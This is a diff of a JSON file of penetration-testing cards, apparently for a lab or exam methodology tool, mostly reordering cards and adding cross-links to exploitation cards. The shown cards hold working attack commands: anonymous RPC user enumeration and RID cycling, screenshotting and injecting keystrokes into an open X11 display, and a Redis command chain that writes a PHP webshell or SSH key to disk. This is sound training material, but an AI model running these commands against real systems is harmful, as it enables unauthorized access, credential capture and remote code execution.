@@ -1101,6 +1101,100 @@
   "install": "nxc_plus is not a stock Kali package. Install it from https://github.com/SoulReap3r/nxc_plus."
  },
  {
+  "id": "v3-sa-11",
+  "phase": "Standalone: Service Enumeration",
+  "title": "RPC / RID cycling (111, 135)",
+  "description": "Linux RPC (111) is the portmapper and points at NFS and other RPC services. On Windows, user enumeration and RID cycling run over the SMB named pipes on 445 (the SAMR and LSARPC interfaces), with 135 as the endpoint mapper - so expect these commands to depend on 445 being open.",
+  "commands": [
+   {
+    "cmd": "rpcclient -U '' -N $IP -c 'enumdomusers'",
+    "explanation": "Ask for the account list in one shot. The fastest path when the null session is allowed"
+   },
+   {
+    "cmd": "nxc smb $IP -u '' -p '' --rid-brute",
+    "explanation": "RID cycling, which often still works when the bulk user-list call is refused",
+    "note": "Goes one identifier at a time, so it is slower and produces a lot of traffic. Reach for it when the direct call is denied."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "enum4linux-ng",
+    "url": "https://github.com/cddmp/enum4linux-ng"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   }
+  ],
+  "guides": [
+   {
+    "label": "SMB Enumeration for Pentesting",
+    "url": "https://arnavtripathy98.medium.com/smb-enumeration-for-penetration-testing-e782a328bf1b"
+   },
+   {
+    "label": "AD Enumeration with rpcclient",
+    "url": "https://www.hackingarticles.in/active-directory-enumeration-rpcclient/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Get a list of real local or domain account names out of this host without a credential, by asking the Windows RPC interfaces directly or by walking RIDs.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "SMB or RPC seen open in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "Target IP set",
+    "need": "target"
+   }
+  ],
+  "expected": "enumdomusers prints lines in the form user:[Administrator] rid:[0x1f4], one per account. RID cycling prints a numbered list pairing each RID with an account or group name. A refusal is an explicit NT_STATUS_ACCESS_DENIED. rpcinfo prints a table of program numbers, versions, protocols and service names.",
+  "interpretation": "NT_STATUS_ACCESS_DENIED from a null session is the expected answer on a current Windows host, and it is a complete result rather than a failure - record it and retry the instant you hold any credential, because the same commands with even a low-privilege account usually dump the full user list. When you do get names, separate the built-ins from the real accounts: Administrator, Guest, DefaultAccount and krbtgt tell you nothing, while a handful of human-looking names is the user list that feeds every credential attack on the box. Watch what the names imply about the host: domain accounts coming back from a supposedly standalone machine mean it is domain-joined and the AD cards apply. RID cycling is useful precisely because it works where the bulk enumeration call is blocked, since it asks about one identifier at a time; it is also slower and noisier, so run it when the direct call is refused rather than alongside it. On the Linux side, 111 is a different question entirely - it tells you which RPC services are registered, and an NFS entry there is your cue to go to the NFS card.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Real account names recovered - save them as your user list for spraying, SMB and web logins"
+   },
+   {
+    "set": "done_none",
+    "when": "Null session explicitly refused, or only built-in accounts returned - COMPLETE until you have a credential"
+   },
+   {
+    "set": "review",
+    "when": "Commands hang, or return an empty list without an access-denied message - that is untested, not clean"
+   },
+   {
+    "set": "blocked",
+    "when": "445 and 135 both filtered, or the connection resets - nothing to enumerate here"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "rpcclient -U '' -N $IP",
+    "explanation": "Interactive null session - useful for trying enumdomgroups, querydispinfo and lsaquery once a null bind works"
+   },
+   {
+    "cmd": "rpcinfo $IP",
+    "explanation": "List the RPC services registered on a Linux host. An NFS entry here sends you to the NFS card"
+   }
+  ],
+  "ports": [
+   "135",
+   "111"
+  ]
+ },
+ {
   "id": "v3-sa-4",
   "phase": "Standalone: Service Enumeration",
   "title": "SMB enumeration (139, 445)",
@@ -1236,100 +1330,13 @@
   "ports": [
    "445",
    "139"
-  ]
- },
- {
-  "id": "v3-sa-11",
-  "phase": "Standalone: Service Enumeration",
-  "title": "RPC / RID cycling (111, 135)",
-  "description": "Linux RPC (111) is the portmapper and points at NFS and other RPC services. On Windows, user enumeration and RID cycling run over the SMB named pipes on 445 (the SAMR and LSARPC interfaces), with 135 as the endpoint mapper - so expect these commands to depend on 445 being open.",
-  "commands": [
-   {
-    "cmd": "rpcclient -U '' -N $IP -c 'enumdomusers'",
-    "explanation": "Ask for the account list in one shot. The fastest path when the null session is allowed"
-   },
-   {
-    "cmd": "nxc smb $IP -u '' -p '' --rid-brute",
-    "explanation": "RID cycling, which often still works when the bulk user-list call is refused",
-    "note": "Goes one identifier at a time, so it is slower and produces a lot of traffic. Reach for it when the direct call is denied."
-   }
   ],
-  "links": [
+  "seeAlso": [
    {
-    "label": "HackTricks – Network Services",
-    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+    "id": "v6-exp-smb",
+    "title": "SMB exploitation - shares, exec and EternalBlue (139, 445)",
+    "why": "what to do with this service once you know what it is"
    }
-  ],
-  "tools": [
-   {
-    "label": "Impacket",
-    "url": "https://github.com/fortra/impacket"
-   },
-   {
-    "label": "enum4linux-ng",
-    "url": "https://github.com/cddmp/enum4linux-ng"
-   },
-   {
-    "label": "NetExec",
-    "url": "https://github.com/Pennyw0rth/NetExec"
-   }
-  ],
-  "guides": [
-   {
-    "label": "SMB Enumeration for Pentesting",
-    "url": "https://arnavtripathy98.medium.com/smb-enumeration-for-penetration-testing-e782a328bf1b"
-   },
-   {
-    "label": "AD Enumeration with rpcclient",
-    "url": "https://www.hackingarticles.in/active-directory-enumeration-rpcclient/"
-   }
-  ],
-  "kind": "check",
-  "objective": "Get a list of real local or domain account names out of this host without a credential, by asking the Windows RPC interfaces directly or by walking RIDs.",
-  "env": "kali",
-  "prereqs": [
-   {
-    "text": "SMB or RPC seen open in the scan",
-    "need": "scan"
-   },
-   {
-    "text": "Target IP set",
-    "need": "target"
-   }
-  ],
-  "expected": "enumdomusers prints lines in the form user:[Administrator] rid:[0x1f4], one per account. RID cycling prints a numbered list pairing each RID with an account or group name. A refusal is an explicit NT_STATUS_ACCESS_DENIED. rpcinfo prints a table of program numbers, versions, protocols and service names.",
-  "interpretation": "NT_STATUS_ACCESS_DENIED from a null session is the expected answer on a current Windows host, and it is a complete result rather than a failure - record it and retry the instant you hold any credential, because the same commands with even a low-privilege account usually dump the full user list. When you do get names, separate the built-ins from the real accounts: Administrator, Guest, DefaultAccount and krbtgt tell you nothing, while a handful of human-looking names is the user list that feeds every credential attack on the box. Watch what the names imply about the host: domain accounts coming back from a supposedly standalone machine mean it is domain-joined and the AD cards apply. RID cycling is useful precisely because it works where the bulk enumeration call is blocked, since it asks about one identifier at a time; it is also slower and noisier, so run it when the direct call is refused rather than alongside it. On the Linux side, 111 is a different question entirely - it tells you which RPC services are registered, and an NFS entry there is your cue to go to the NFS card.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Real account names recovered - save them as your user list for spraying, SMB and web logins"
-   },
-   {
-    "set": "done_none",
-    "when": "Null session explicitly refused, or only built-in accounts returned - COMPLETE until you have a credential"
-   },
-   {
-    "set": "review",
-    "when": "Commands hang, or return an empty list without an access-denied message - that is untested, not clean"
-   },
-   {
-    "set": "blocked",
-    "when": "445 and 135 both filtered, or the connection resets - nothing to enumerate here"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "rpcclient -U '' -N $IP",
-    "explanation": "Interactive null session - useful for trying enumdomgroups, querydispinfo and lsaquery once a null bind works"
-   },
-   {
-    "cmd": "rpcinfo $IP",
-    "explanation": "List the RPC services registered on a Linux host. An NFS entry here sends you to the NFS card"
-   }
-  ],
-  "ports": [
-   "135",
-   "111"
   ]
  },
  {
@@ -1560,6 +1567,13 @@
   ],
   "ports": [
    "21"
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-exp-ftp",
+    "title": "FTP exploitation - anonymous write and credential reuse (21)",
+    "why": "what to do with this service once you know what it is"
+   }
   ]
  },
  {
@@ -1647,6 +1661,13 @@
   },
   "ports": [
    "2049"
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-exp-nfs",
+    "title": "NFS exploitation - no_root_squash to root (2049)",
+    "why": "what to do with this service once you know what it is"
+   }
   ]
  },
  {
@@ -1721,6 +1742,11 @@
     "id": "v3-sa-8",
     "title": "NFS enumeration (2049)",
     "why": "the other unauthenticated network filesystem to check on the same host"
+   },
+   {
+    "id": "v6-exp-rsync",
+    "title": "rsync exploitation - reading and writing a module (873)",
+    "why": "what to do with this service once you know what it is"
    }
   ]
  },
@@ -1787,6 +1813,11 @@
     "id": "v4-recon-udp",
     "title": "UDP scanning",
     "why": "the scan that has to run before this port is ever seen"
+   },
+   {
+    "id": "v6-exp-tftp",
+    "title": "TFTP exploitation - blind writes into a served directory (69 UDP)",
+    "why": "what to do with this service once you know what it is"
    }
   ]
  },
@@ -2168,6 +2199,13 @@
   },
   "ports": [
    "161"
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-exp-snmp",
+    "title": "SNMP exploitation - write community to command execution (161 UDP)",
+    "why": "what to do with this service once you know what it is"
+   }
   ]
  },
  {
@@ -2258,6 +2296,13 @@
   ],
   "ports": [
    "25"
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-exp-mail",
+    "title": "Mail exploitation - relay, mailbox access and the client-side handoff (25, 110, 143)",
+    "why": "what to do with this service once you know what it is"
+   }
   ]
  },
  {
@@ -2343,6 +2388,13 @@
   "ports": [
    "110",
    "143"
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-exp-mail",
+    "title": "Mail exploitation - relay, mailbox access and the client-side handoff (25, 110, 143)",
+    "why": "what to do with this service once you know what it is"
+   }
   ]
  },
  {
@@ -2420,6 +2472,11 @@
     "id": "v3-sa-5",
     "title": "SSH enumeration (22)",
     "why": "where the usernames you just collected are worth trying next"
+   },
+   {
+    "id": "v6-exp-runix",
+    "title": "r-services exploitation - trust relationships without a password (512-514)",
+    "why": "what to do with this service once you know what it is"
    }
   ]
  },
@@ -2486,7 +2543,14 @@
   ],
   "links": [],
   "tools": [],
-  "install": "xspy is not packaged on this Kali; xwd, convert and xdotool are installed and cover screenshot and window enumeration."
+  "install": "xspy is not packaged on this Kali; xwd, convert and xdotool are installed and cover screenshot and window enumeration.",
+  "seeAlso": [
+   {
+    "id": "v6-exp-x11",
+    "title": "X11 exploitation - keystrokes and screenshots from an open display (6000-6010)",
+    "why": "what to do with this service once you know what it is"
+   }
+  ]
  },
  {
   "id": "v3-sa-12",
@@ -2604,6 +2668,16 @@
     "id": "v6-svc-postgres",
     "title": "PostgreSQL enumeration (5432)",
     "why": "the third database engine, which this card does not cover"
+   },
+   {
+    "id": "v6-exp-mssql",
+    "title": "MSSQL exploitation - xp_cmdshell, impersonation and hash capture (1433)",
+    "why": "what to do with this service once you know what it is"
+   },
+   {
+    "id": "v6-exp-mysql",
+    "title": "MySQL exploitation - file read, file write and a webshell (3306)",
+    "why": "the MySQL half of this card, once you have a login"
    }
   ]
  },
@@ -2683,6 +2757,11 @@
     "id": "v3-web-2",
     "title": "SQL injection — PostgreSQL techniques",
     "why": "the same engine reached through a web application instead"
+   },
+   {
+    "id": "v6-exp-postgres",
+    "title": "PostgreSQL exploitation - COPY FROM PROGRAM to a shell (5432)",
+    "why": "what to do with this service once you know what it is"
    }
   ]
  },
@@ -2749,7 +2828,14 @@
   ],
   "links": [],
   "tools": [],
-  "install": "sqlplus and odat are not installed on this Kali. odat comes from GitHub (odat.sh) and sqlplus from the Oracle Instant Client; install only if a SID and credential make it worth the time."
+  "install": "sqlplus and odat are not installed on this Kali. odat comes from GitHub (odat.sh) and sqlplus from the Oracle Instant Client; install only if a SID and credential make it worth the time.",
+  "seeAlso": [
+   {
+    "id": "v6-exp-oracle",
+    "title": "Oracle exploitation - default accounts and file access (1521)",
+    "why": "what to do with this service once you know what it is"
+   }
+  ]
  },
  {
   "id": "v3-sa-14",
@@ -2836,6 +2922,13 @@
   },
   "ports": [
    "6379"
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-exp-redis",
+    "title": "Redis exploitation - writing a key into a file that runs (6379)",
+    "why": "what to do with this service once you know what it is"
+   }
   ]
  },
  {
@@ -2912,6 +3005,11 @@
     "id": "v3-web-5",
     "title": "SQL injection — NoSQL injection (MongoDB)",
     "why": "the same engine reached through a web application instead"
+   },
+   {
+    "id": "v6-exp-nosql",
+    "title": "NoSQL exploitation - CouchDB, Elasticsearch and MongoDB (5984, 9200, 27017)",
+    "why": "what to do with this service once you know what it is"
    }
   ],
   "install": "No mongosh or mongo client is installed on this Kali — the nmap mongodb-info script covers fingerprinting, and deeper work needs a client installed first."
@@ -2998,6 +3096,13 @@
   "ports": [
    "5985",
    "5986"
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-exp-winrm",
+    "title": "WinRM exploitation - cashing in a Windows credential (5985, 5986)",
+    "why": "what to do with this service once you know what it is"
+   }
   ]
  },
  {
@@ -3090,6 +3195,13 @@
   ],
   "ports": [
    "22"
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-exp-ssh",
+    "title": "SSH exploitation - key reuse, found keys and targeted spraying (22)",
+    "why": "what to do with this service once you know what it is"
+   }
   ]
  },
  {
@@ -3183,6 +3295,13 @@
   ],
   "ports": [
    "3389"
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-exp-rdp",
+    "title": "RDP exploitation - interactive logon and pass the hash (3389)",
+    "why": "what to do with this service once you know what it is"
+   }
   ]
  },
  {
@@ -3263,6 +3382,13 @@
   ],
   "ports": [
    "5900"
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-exp-vnc",
+    "title": "VNC exploitation - stored passwords and open desktops (5900+)",
+    "why": "what to do with this service once you know what it is"
+   }
   ]
  },
  {
@@ -3433,7 +3559,14 @@
   ],
   "conditional": {
    "when": "an HTTP service on this host identifies as Apache Tomcat, on any port"
-  }
+  },
+  "seeAlso": [
+   {
+    "id": "v6-exp-tomcat",
+    "title": "Tomcat exploitation - manager to WAR to shell (8080, 8443)",
+    "why": "what to do with this service once you know what it is"
+   }
+  ]
  },
  {
   "id": "v6-svc-ajp",
@@ -3498,6 +3631,11 @@
     "id": "v3-web-17",
     "title": "Tomcat manager exploitation",
     "why": "where a credential recovered from web.xml is spent"
+   },
+   {
+    "id": "v6-exp-ajp",
+    "title": "AJP / Ghostcat exploitation - reading Tomcat files through 8009",
+    "why": "what to do with this service once you know what it is"
    }
   ],
   "install": "The nmap script http-vuln-cve2020-1938 is not shipped on this Kali — use searchsploit to find a standalone Ghostcat exploit instead."
@@ -3659,6 +3797,11 @@
     "id": "v3-ref-3b",
     "title": "Proxychains configuration",
     "why": "how to point the rest of your tooling through the proxy you just found"
+   },
+   {
+    "id": "v6-exp-proxy",
+    "title": "Open proxy exploitation - reaching what you could not reach (3128, 1080, 8080)",
+    "why": "what to do with this service once you know what it is"
    }
   ]
  },
@@ -4174,71 +4317,6 @@
   ]
  },
  {
-  "id": "v6-exp-x11",
-  "phase": "Standalone: Service Exploitation",
-  "title": "X11 exploitation - keystrokes and screenshots from an open display (6000-6010)",
-  "description": "An X server with access control disabled lets any host on the network read its screen and inject input. On a box where someone is logged in, that is a credential capture.",
-  "commands": [
-   {
-    "cmd": "xdpyinfo -display $IP:0",
-    "explanation": "Confirm the display accepts you. No authorisation protocol specified means access control is off"
-   },
-   {
-    "cmd": "xwd -root -display $IP:0 -out /tmp/x11.xwd && convert /tmp/x11.xwd /tmp/x11.png",
-    "explanation": "Screenshot the whole desktop. Open the png and read what is on screen"
-   },
-   {
-    "cmd": "xdotool -display $IP:0 key --window root ctrl+alt+t",
-    "explanation": "Inject input. A terminal you open on their desktop is a shell, though a very visible one"
-   },
-   {
-    "cmd": "xwininfo -root -tree -display $IP:0",
-    "explanation": "List every window with its title - often enough on its own to name the application holding the credential"
-   }
-  ],
-  "kind": "check",
-  "env": "kali",
-  "objective": "Turn an unauthenticated X display into what the logged-in user is seeing and typing.",
-  "ports": [
-   "6000",
-   "6001"
-  ],
-  "expected": "xdpyinfo prints a long display capability dump on success, or No protocol specified / cannot open display on failure. xwd writes a file you convert and view. xwininfo prints an indented window tree with titles.",
-  "interpretation": "The screenshot is the fastest payoff and the one to take first - a terminal, a password manager or a logged-in application visible on screen frequently resolves the box without any further work. Reading keystrokes is the stronger attack but needs a key logger rather than xdotool, and xspy is not installed here, so plan on the screenshot and the window tree as your realistic routes. Input injection works but is loud in a way that matters even in a lab: you are typing on somebody else’s visible desktop, and on the exam the box may be scripted to react. Use it only when you have a specific thing to type. If xdpyinfo is refused, access control is on and there is nothing further here without a cookie from the filesystem - note it and move on rather than grinding.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service"
-   },
-   {
-    "set": "done_none",
-    "when": "Every route here was tried and the service gives nothing"
-   },
-   {
-    "set": "working",
-    "when": "A route is open and you are still working it"
-   },
-   {
-    "set": "blocked",
-    "when": "The route exists but you are missing the credential or access it needs"
-   }
-  ],
-  "prereqs": [
-   {
-    "text": "6000-6010 open on this host",
-    "need": "scan"
-   }
-  ],
-  "install": "xdotool, xwd and xwininfo are present. xspy for keystroke capture is not installed and has no Kali package.",
-  "seeAlso": [
-   {
-    "id": "v6-svc-x11",
-    "title": "X11 enumeration (6000-6010)",
-    "why": "the access control check this card follows"
-   }
-  ]
- },
- {
   "id": "v6-exp-runix",
   "phase": "Standalone: Service Exploitation",
   "title": "r-services exploitation - trust relationships without a password (512-514)",
@@ -4301,6 +4379,71 @@
     "id": "v6-svc-runix",
     "title": "Legacy UNIX services - finger, rexec, rlogin, rsh (79, 512-514)",
     "why": "the account list this card needs"
+   }
+  ]
+ },
+ {
+  "id": "v6-exp-x11",
+  "phase": "Standalone: Service Exploitation",
+  "title": "X11 exploitation - keystrokes and screenshots from an open display (6000-6010)",
+  "description": "An X server with access control disabled lets any host on the network read its screen and inject input. On a box where someone is logged in, that is a credential capture.",
+  "commands": [
+   {
+    "cmd": "xdpyinfo -display $IP:0",
+    "explanation": "Confirm the display accepts you. No authorisation protocol specified means access control is off"
+   },
+   {
+    "cmd": "xwd -root -display $IP:0 -out /tmp/x11.xwd && convert /tmp/x11.xwd /tmp/x11.png",
+    "explanation": "Screenshot the whole desktop. Open the png and read what is on screen"
+   },
+   {
+    "cmd": "xdotool -display $IP:0 key --window root ctrl+alt+t",
+    "explanation": "Inject input. A terminal you open on their desktop is a shell, though a very visible one"
+   },
+   {
+    "cmd": "xwininfo -root -tree -display $IP:0",
+    "explanation": "List every window with its title - often enough on its own to name the application holding the credential"
+   }
+  ],
+  "kind": "check",
+  "env": "kali",
+  "objective": "Turn an unauthenticated X display into what the logged-in user is seeing and typing.",
+  "ports": [
+   "6000",
+   "6001"
+  ],
+  "expected": "xdpyinfo prints a long display capability dump on success, or No protocol specified / cannot open display on failure. xwd writes a file you convert and view. xwininfo prints an indented window tree with titles.",
+  "interpretation": "The screenshot is the fastest payoff and the one to take first - a terminal, a password manager or a logged-in application visible on screen frequently resolves the box without any further work. Reading keystrokes is the stronger attack but needs a key logger rather than xdotool, and xspy is not installed here, so plan on the screenshot and the window tree as your realistic routes. Input injection works but is loud in a way that matters even in a lab: you are typing on somebody else’s visible desktop, and on the exam the box may be scripted to react. Use it only when you have a specific thing to type. If xdpyinfo is refused, access control is on and there is nothing further here without a cookie from the filesystem - note it and move on rather than grinding.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service"
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "6000-6010 open on this host",
+    "need": "scan"
+   }
+  ],
+  "install": "xdotool, xwd and xwininfo are present. xspy for keystroke capture is not installed and has no Kali package.",
+  "seeAlso": [
+   {
+    "id": "v6-svc-x11",
+    "title": "X11 enumeration (6000-6010)",
+    "why": "the access control check this card follows"
    }
   ]
  },
@@ -4517,70 +4660,6 @@
   ]
  },
  {
-  "id": "v6-exp-redis",
-  "phase": "Standalone: Service Exploitation",
-  "title": "Redis exploitation - writing a key into a file that runs (6379)",
-  "description": "Redis saves its database to a path you control. Set the path to a directory that matters, set a key to your payload, and the save writes your content to disk as the redis user.",
-  "commands": [
-   {
-    "cmd": "redis-cli -h $IP info server",
-    "explanation": "Confirm no authentication and read the version and config file path. NOAUTH means you need a password first"
-   },
-   {
-    "cmd": "redis-cli -h $IP config get dir",
-    "explanation": "Where saves currently land, and whether you are allowed to change it. A refusal ends the write route here"
-   },
-   {
-    "cmd": "redis-cli -h $IP config set dir /var/www/html && redis-cli -h $IP config set dbfilename s.php && redis-cli -h $IP set x '<?php system($_GET[0]); ?>' && redis-cli -h $IP save",
-    "explanation": "The webshell write in full. Point dir at the webroot you found during web enumeration"
-   },
-   {
-    "cmd": "redis-cli -h $IP config set dir /var/lib/redis/.ssh",
-    "explanation": "The other target: write authorized_keys instead when the redis user has a usable home and SSH is open"
-   }
-  ],
-  "kind": "check",
-  "env": "kali",
-  "objective": "Turn an unauthenticated Redis into a file write, and that write into an SSH key or a webshell.",
-  "ports": [
-   "6379",
-   "11211"
-  ],
-  "expected": "info server prints a block of version and path fields, or NOAUTH Authentication required. config get dir prints the current directory or an error when config is renamed. Each config set and the final save print OK.",
-  "interpretation": "This is a file write dressed up as a database, so the only real question is where to point it. The webroot is the first choice when a web service is open, because a shell there executes immediately and needs nothing else. The redis user home with an authorized_keys file is the second, and it only pays when SSH is also open and that user has a shell. The RDB file gets a short binary header and footer around your content, which breaks nothing for PHP and nothing for authorized_keys as long as you pad your key with newlines either side. A renamed or disabled CONFIG command ends the write route cleanly - do not grind on it. Fall back to reading the keyspace, because session tokens and cached credentials in Redis have carried boxes on their own. Memcached on 11211 is the same idea with less reach: you can read cached objects, but there is no equivalent write to disk.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service"
-   },
-   {
-    "set": "done_none",
-    "when": "Every route here was tried and the service gives nothing"
-   },
-   {
-    "set": "working",
-    "when": "A route is open and you are still working it"
-   },
-   {
-    "set": "blocked",
-    "when": "The route exists but you are missing the credential or access it needs"
-   }
-  ],
-  "prereqs": [
-   {
-    "text": "6379 open on this host",
-    "need": "scan"
-   }
-  ],
-  "seeAlso": [
-   {
-    "id": "v3-sa-14",
-    "title": "Redis / Memcached / unusual services",
-    "why": "the no-auth check this card follows"
-   }
-  ]
- },
- {
   "id": "v6-exp-oracle",
   "phase": "Standalone: Service Exploitation",
   "title": "Oracle exploitation - default accounts and file access (1521)",
@@ -4641,6 +4720,70 @@
     "id": "v6-svc-oracle",
     "title": "Oracle TNS enumeration (1521)",
     "why": "the SID this card needs"
+   }
+  ]
+ },
+ {
+  "id": "v6-exp-redis",
+  "phase": "Standalone: Service Exploitation",
+  "title": "Redis exploitation - writing a key into a file that runs (6379)",
+  "description": "Redis saves its database to a path you control. Set the path to a directory that matters, set a key to your payload, and the save writes your content to disk as the redis user.",
+  "commands": [
+   {
+    "cmd": "redis-cli -h $IP info server",
+    "explanation": "Confirm no authentication and read the version and config file path. NOAUTH means you need a password first"
+   },
+   {
+    "cmd": "redis-cli -h $IP config get dir",
+    "explanation": "Where saves currently land, and whether you are allowed to change it. A refusal ends the write route here"
+   },
+   {
+    "cmd": "redis-cli -h $IP config set dir /var/www/html && redis-cli -h $IP config set dbfilename s.php && redis-cli -h $IP set x '<?php system($_GET[0]); ?>' && redis-cli -h $IP save",
+    "explanation": "The webshell write in full. Point dir at the webroot you found during web enumeration"
+   },
+   {
+    "cmd": "redis-cli -h $IP config set dir /var/lib/redis/.ssh",
+    "explanation": "The other target: write authorized_keys instead when the redis user has a usable home and SSH is open"
+   }
+  ],
+  "kind": "check",
+  "env": "kali",
+  "objective": "Turn an unauthenticated Redis into a file write, and that write into an SSH key or a webshell.",
+  "ports": [
+   "6379",
+   "11211"
+  ],
+  "expected": "info server prints a block of version and path fields, or NOAUTH Authentication required. config get dir prints the current directory or an error when config is renamed. Each config set and the final save print OK.",
+  "interpretation": "This is a file write dressed up as a database, so the only real question is where to point it. The webroot is the first choice when a web service is open, because a shell there executes immediately and needs nothing else. The redis user home with an authorized_keys file is the second, and it only pays when SSH is also open and that user has a shell. The RDB file gets a short binary header and footer around your content, which breaks nothing for PHP and nothing for authorized_keys as long as you pad your key with newlines either side. A renamed or disabled CONFIG command ends the write route cleanly - do not grind on it. Fall back to reading the keyspace, because session tokens and cached credentials in Redis have carried boxes on their own. Memcached on 11211 is the same idea with less reach: you can read cached objects, but there is no equivalent write to disk.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service"
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "6379 open on this host",
+    "need": "scan"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-14",
+    "title": "Redis / Memcached / unusual services",
+    "why": "the no-auth check this card follows"
    }
   ]
  },
